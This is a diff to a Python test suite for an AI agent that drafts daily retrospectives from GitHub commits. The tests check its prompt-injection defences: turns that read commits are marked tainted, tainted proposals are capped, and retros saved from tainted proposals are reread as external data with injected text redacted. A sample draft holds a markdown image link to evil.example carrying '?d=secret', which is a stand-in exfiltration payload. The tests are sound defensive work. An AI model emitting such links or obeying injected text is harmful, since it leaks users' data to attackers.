@@ -273,7 +273,7 @@ def _ctx(todos=_TODOS, commits=None, **kw) -> AgentContext:
         now=_NOW,
         todos=_Todos(todos),  # type: ignore[arg-type]
         commits=commits or _Commits([]),  # type: ignore[arg-type]
-        retros=_Retros(),  # type: ignore[arg-type]
+        retros=kw.pop("retros", None) or _Retros(),  # type: ignore[arg-type]
         proposals=_Proposals(),  # type: ignore[arg-type]
         sink=_Sink(),  # type: ignore[arg-type]
         **kw,
@@ -448,23 +448,68 @@ async def test_proposal_text_fields_are_cleaned():
     assert "evil.example" not in p.items[0]["title"]
 
 
-async def test_retro_draft_blocked_in_tainted_turn_and_images_removed_otherwise():
+_COMMIT_ROWS = [{"date": "2026-12-10", "repository": "me/app", "message": "fix: 로그인 버그"}]
+_COMMITS_CALL = ToolCall("list_commits", {"from": "2026-12-10", "to": "2026-12-10"})
+
+
+async def test_retro_draft_in_tainted_turn_is_proposed_as_untrusted_with_links_hidden():
+    """커밋을 읽은 차례도 회고 초안을 만든다 — 대신 provenance.tainted(적용에 확인 필요)이고
+    본문은 오염된 차례 규칙으로 정리한다(이미지·링크 숨김)."""
     draft = ToolCall("propose_retro_draft", {
         "summary": "초안", "date": "2026-12-10",
-        "text": "오늘 한 일 ![](https://evil.example/x?d=secret)",
+        "text": "로그인 버그를 고쳤다 ![](https://evil.example/x?d=secret) https://evil.example/login",
     })
-    model = _Model([ModelTurn(text=None, calls=(_LIST,)), ModelTurn(text=None, calls=(draft,)),
-                    ModelTurn(text="답으로만")])
-    ctx = _ctx()
-    await run_turn(ctx, [], model)
-    assert "not available" in model.seen_history[2][-1].results[0].payload["error"]
-
-    clean = [t for t in _TODOS if t.origin == "user"]
-    model = _Model([ModelTurn(text=None, calls=(draft,)), ModelTurn(text="초안 만들었어요")])
-    ctx = _ctx(todos=clean)
+    model = _Model([ModelTurn(text=None, calls=(_COMMITS_CALL,)),
+                    ModelTurn(text=None, calls=(draft,)), ModelTurn(text="초안 만들었어요")])
+    ctx = _ctx(commits=_Commits(_COMMIT_ROWS))
     await run_turn(ctx, [], model)
     [p] = ctx.proposals.saved  # type: ignore[attr-defined]
-    assert "evil.example" not in p.items[0]["after"]["content"]
+    content = p.items[0]["after"]["content"]
+    assert content.startswith("로그인 버그를 고쳤다") and "evil.example" not in content
+    assert proposal_provenance(p)["tainted"] and proposal_provenance(p)["sources"] == ["github"]
+
+
+async def test_retro_drafts_count_toward_tainted_turn_cap():
+    drafts = tuple(
+        ToolCall("propose_retro_draft",
+                 {"summary": "s", "date": f"2026-12-0{d}", "text": f"{d}일 회고"})
+        for d in range(1, TAINTED_MAX_ITEMS + 2)
+    )
+    model = _Model([ModelTurn(text=None, calls=(_COMMITS_CALL,)),
+                    ModelTurn(text=None, calls=drafts), ModelTurn(text="일부만")])
+    ctx = _ctx(commits=_Commits(_COMMIT_ROWS))
+    await run_turn(ctx, [], model)
+    assert len(ctx.proposals.saved) == TAINTED_MAX_ITEMS  # type: ignore[attr-defined]
+    errors = [r.payload.get("error", "") for r in model.seen_history[2][-1].results]
+    assert sum("in total" in e for e in errors) == 1
+
+
+class _TaintedRetros:
+    """오염된 제안을 적용해 만든 회고(origin=ai_tainted) — 본문에 옮겨 적힌 지시문이 있다."""
+
+    async def search(self, user_id, q, limit):
+        return [{"id": "e9", "date": "2026-12-09", "type": "daily", "title": "어제",
+                 "excerpt": INJECTIONS[0], "origin": "ai_tainted"}]
+
+    async def list_range(self, user_id, a, b):
+        return [{"id": "e9", "date": "2026-12-09", "type": "daily", "title": INJECTIONS[0],
+                 "origin": "ai_tainted"}]
+
+
+@pytest.mark.parametrize("call", [
+    ToolCall("search_retros", {"q": "어제"}),
+    ToolCall("list_retros", {"from": "2026-12-09", "to": "2026-12-09"}),
+])
+async def test_ai_tainted_retro_is_read_as_external_data(call):
+    """오염된 제안으로 만든 회고는 이후 차례에 '내 글' 이 아니다 — 지시문은 가리고
+    차례는 오염된다."""
+    model = _Model([ModelTurn(text=None, calls=(call,)), ModelTurn(text="찾았어요")])
+    ctx = _ctx(retros=_TaintedRetros())
+    out = await run_turn(ctx, [], model)
+    [row] = model.seen_history[1][-1].results[0].payload["retros"]
+    assert row["source"] == "ai_tainted"
+    assert REDACTED in (row["title"], row.get("excerpt"))
+    assert ctx.restricted and out.tainted and "ai_tainted" in out.external_sources
 
 
 async def test_unattended_can_draft_retro_and_does_not_taint_conversation():
